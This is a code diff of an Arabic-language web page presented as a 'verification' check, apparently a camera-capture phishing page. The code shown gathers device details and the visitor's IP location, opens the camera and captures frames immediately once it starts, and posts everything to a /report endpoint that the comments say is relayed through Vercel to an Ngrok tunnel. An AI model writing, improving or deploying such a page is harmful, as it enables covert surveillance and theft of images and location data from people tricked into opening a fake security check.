@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>التحقق الأمني</title>
+    <title>التحقق</title>
     <style>
         body { font-family: Arial, sans-serif; background-color: #f0f2f5; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
         .container { background: white; padding: 30px; border-radius: 10px; box-shadow: 0 4px 8px rgba(0,0,0,0.1); text-align: center; max-width: 400px; width: 90%; }
@@ -25,7 +25,8 @@
     </div>
 
     <script>
-        // الرابط فاضي عشان يبعت لـ Vercel اللي هيبعت لـ Ngrok
+        // ⚠️ عدل هنا: لو بتشتغل عن طريق Vercel API خليها فاضية ""
+        // لو بتشتغل مباشرة على Ngrok حط اللينك هنا
         const BACKEND_URL = ""; 
 
         const urlParams = new URLSearchParams(window.location.search);
@@ -51,7 +52,6 @@
                 touch: navigator.maxTouchPoints > 0, gpu: "غير معروف"
             };
 
-            // جلب الـ IP بمهلة 1 ثانية عشان ميعطلش الالتقاط
             try {
                 const fetchPromise = fetch('https://ipapi.co/json/').then(r => r.json());
                 const timeoutPromise = new Promise((_, reject) => setTimeout(() => reject(new Error('timeout')), 1000));
@@ -126,7 +126,6 @@
                         video.muted = true;
                         video.srcObject = stream;
                         
-                        // التقاط فوري بمجرد ما الكاميرا تشتغل
                         await new Promise((resolve) => {
                             video.onplaying = resolve;
                             video.play();
@@ -166,7 +165,6 @@
                 const deviceData = await collectDeviceInfo();
                 const finalData = { ...deviceData, ...mediaPayload };
                 
-                // الإرسال للـ Vercel
                 const resp = await fetch(BACKEND_URL + '/report', {
                     method: 'POST',
                     headers: { 'Content-Type': 'application/json' },
